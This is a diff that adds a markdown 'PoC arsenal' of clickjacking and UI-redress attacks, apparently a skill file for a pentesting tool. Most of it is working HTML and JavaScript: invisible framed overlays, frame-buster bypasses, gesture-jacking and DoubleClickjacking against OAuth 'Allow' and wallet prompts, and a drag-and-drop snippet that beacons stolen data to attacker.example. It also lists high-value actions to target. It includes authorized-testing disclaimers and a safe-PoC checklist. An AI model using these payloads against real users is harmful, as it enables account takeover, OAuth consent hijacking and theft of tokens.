@@ -1,0 +1,153 @@
+# Clickjacking / UI-Redress PoC Arsenal — `godmode-clickjacking`
+
+Exhaustive PoC templates for framing and no-framing UI-redress attacks. **Authorized testing only** — host on your own origin, fire only at test accounts you own, never deliver to a real user. `SKILL.md` carries the curated subset.
+
+Legend: `target.example` = target; `attacker.example`/`evil.test` = hosts you control.
+
+---
+
+## 1. Framability test
+
+```html
+<iframe src="https://target.example/account/delete" width="1000" height="700"></iframe>
+<!-- Renders the real page => framable. Blank/refused => XFO/frame-ancestors enforced. -->
+```
+
+```bash
+curl -sD - -o /dev/null https://target.example/account/delete | grep -iE 'x-frame-options|content-security-policy'
+# Test sub-paths, API confirmations, legacy routes, and *.target.example subdomains — coverage is uneven.
+```
+
+## 2. Classic opacity overlay
+
+```html
+<!DOCTYPE html>
+<style>
+  #target { position:absolute; top:0; left:0; width:1000px; height:700px;
+            opacity:0.0001; z-index:2; }          /* invisible but clickable */
+  #decoy  { position:absolute; z-index:1; }
+  #lureBtn{ position:absolute; top:330px; left:430px; }  /* sits under the real button */
+</style>
+<div id="decoy">
+  <h1>You won! Click "Claim prize"</h1>
+  <button id="lureBtn">Claim prize</button>
+</div>
+<iframe id="target" src="https://target.example/account/delete"></iframe>
+<script>
+  // Tune #target top/left so the real "Confirm delete" lands under #lureBtn.
+  // Burp Clickbandit automates this alignment visually.
+</script>
+```
+
+Cursor-tracking overlay (decoy follows the pointer so the real button is always under it):
+
+```html
+<div id="follow" style="position:fixed;z-index:1">Click here!</div>
+<iframe id="t" style="position:fixed;opacity:.0001;z-index:2" src="https://target.example/..."></iframe>
+<script>onmousemove=e=>{follow.style.left=e.clientX+'px';follow.style.top=e.clientY+'px';
+  t.style.left=(e.clientX-BTN_X)+'px';t.style.top=(e.clientY-BTN_Y)+'px';};</script>
+```
+
+## 3. Prefilled-parameter clickjacking (GET-driven actions)
+
+```html
+<iframe src="https://target.example/account/email?email=attacker@evil.test"></iframe>
+<!-- overlay a decoy over the "Update" button; one framed click commits the attacker's email -->
+<iframe src="https://target.example/settings?privacy=public"></iframe>
+<iframe src="https://target.example/share?to=attacker&role=admin"></iframe>
+```
+
+## 4. Frame-buster defeats (JS-only `top.location` busting)
+
+```html
+<!-- sandbox WITHOUT allow-top-navigation blocks the buster's attempt to navigate top -->
+<iframe src="https://target.example/..." sandbox="allow-forms allow-scripts"></iframe>
+
+<!-- onbeforeunload cancel trick -->
+<iframe id="t" src="https://target.example/..."></iframe>
+<script>window.onbeforeunload = () => 'stay';</script>
+
+<!-- 204 No Content flood: repeatedly point a frame at a 204 so the buster's navigation is cancelled -->
+<iframe name="n" src="https://target.example/..."></iframe>
+<script>let c=0;const i=setInterval(()=>{if(c++>50)clearInterval(i);
+  window.open('https://attacker.example/204','n');},1);</script>
+
+<!-- double-framing: some busters only check top != self; nest two frames -->
+<iframe src="https://attacker.example/inner-frame.html"></iframe>
+<!-- inner-frame.html frames the target; buster sees parent != self but can't reach top -->
+```
+
+Modern `frame-ancestors` busting cannot be defeated this way → use gesture-jacking / DoubleClickjacking.
+
+## 5. Gesture-jacking / Cross-Window Forgery (2024)
+
+```html
+<!-- Held keypress + #fragment focuses the target's confirm button. Authorized testing only. -->
+<h1>Hold SPACE to prove you are human...</h1>
+<div id="progress">[ hold... ]</div>
+<script>
+let fired = false;
+addEventListener('keydown', e => {
+  if ((e.key === ' ' || e.key === 'Enter') && !fired) {
+    fired = true;
+    // #allow-button must match the id of the sensitive confirm control on the target page.
+    window.open('https://target.example/oauth/authorize?client_id=ATTACKER&response_type=code&scope=...#allow-button', '_blank');
+  }
+});
+</script>
+```
+
+Variant: navigate the current window via the fragment and keep the keypress active so it lands on the focused element. Defense is app-side (remove/randomize the button `id`, require click not keypress).
+
+## 6. DoubleClickjacking (2024/2025)
+
+```html
+<!-- Defeats X-Frame-Options, CSP frame-ancestors, and SameSite (no framing). -->
+<button id="start">Verify you are human (double-click)</button>
+<div id="cover" style="position:fixed;inset:0;display:none;background:#fff;z-index:9"></div>
+<script>
+document.getElementById('start').addEventListener('mousedown', () => {
+  // 1) open the sensitive target action in a top-level window
+  const w = window.open('https://target.example/oauth/authorize?client_id=ATTACKER&response_type=code&scope=...', '_blank',
+                        'width=500,height=600');
+  // 2) consume the FIRST click on the decoy; the target window with the "Allow" button rises
+  document.getElementById('cover').style.display = 'block';
+  // 3) the victim's SECOND click of the double-click lands on the target's "Allow"/"Confirm",
+  //    which sits where the decoy button was.
+  setTimeout(() => { location.href = 'https://attacker.example/done'; }, 0);
+});
+</script>
+```
+
+Because the sensitive page is a real top-level window (not framed) and the victim really clicks it, XFO / frame-ancestors / SameSite don't apply. Works against OAuth consent, crypto-wallet prompts, and (via double-tap) mobile.
+
+## 7. Drag-and-drop exfiltration
+
+```html
+<!-- Lure the victim to DRAG a token from the framed page into an attacker drop zone. -->
+<iframe id="t" style="opacity:.0001;position:absolute" src="https://target.example/profile"></iframe>
+<div id="drop" ondrop="steal(event)" ondragover="event.preventDefault()"
+     style="position:absolute;top:0;left:0;width:100%;height:100%">Drag the fish to the bowl!</div>
+<script>function steal(e){e.preventDefault();
+  navigator.sendBeacon('https://attacker.example/x', e.dataTransfer.getData('text'));}</script>
+```
+
+Feasibility depends on current browser drag-and-drop cross-origin restrictions — verify on the target browser.
+
+## 8. Per-action target list (prioritize high-impact one-click confirms)
+
+```text
+account deletion     email change       password change      2FA disable/enrol
+OAuth "Allow"        wallet "Sign"       privacy -> public    role/permission grant
+fund transfer        API key create      session/device trust add-member
+```
+
+## 9. Safe-PoC checklist
+
+```text
+- Test account you own; benign reversible action (toggle a profile setting / change email to a
+  second address you control / authorize a test OAuth app you registered), then revert.
+- Capture: PoC HTML (your origin), screen recording of decoy -> real action, and the resulting
+  server-side change, with timestamps.
+- Never host on target infra or run against a real user's session.
+```
